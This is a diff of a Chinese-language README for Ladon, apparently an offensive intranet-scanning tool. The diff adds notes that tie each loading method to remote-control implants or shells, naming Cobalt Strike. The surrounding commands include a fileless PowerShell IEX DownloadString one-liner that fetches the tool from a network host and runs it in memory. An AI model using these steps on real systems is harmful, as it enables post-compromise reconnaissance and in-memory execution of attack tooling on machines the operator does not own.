@@ -4,6 +4,7 @@
 
 ### 用法
 #### 0x001 PowerShell本地加载<br>
+适用于支持PowerShell交互远控或Shell，如Cobalt Strike
 ```bash
 > powershell 
 > Import-Module .\Ladon.ps1
@@ -12,12 +13,14 @@
 <img src=https://k8gege.github.io/k8img/Ladon/PowerLadon.gif></img>
 
 #### 0x002 Cmd本地加载
+适用于传统远控或Shell只支持CMD交互
 ```bash
 > powershell Import-Module .\Ladon.ps1;Ladon OnlinePC
 ```
 <img src=https://k8gege.github.io/k8img/Ladon/ps/CmdPSLadon.gif></img>
 
 #### 0x003 Cmd远程加载
+适用于传统远控或Shell只支持CMD交互
 ```bash
 > powershell "IEX (New-Object Net.WebClient).DownloadString('http://192.168.1.5:800/Ladon.ps1'); Ladon OnlinePC"
 ```
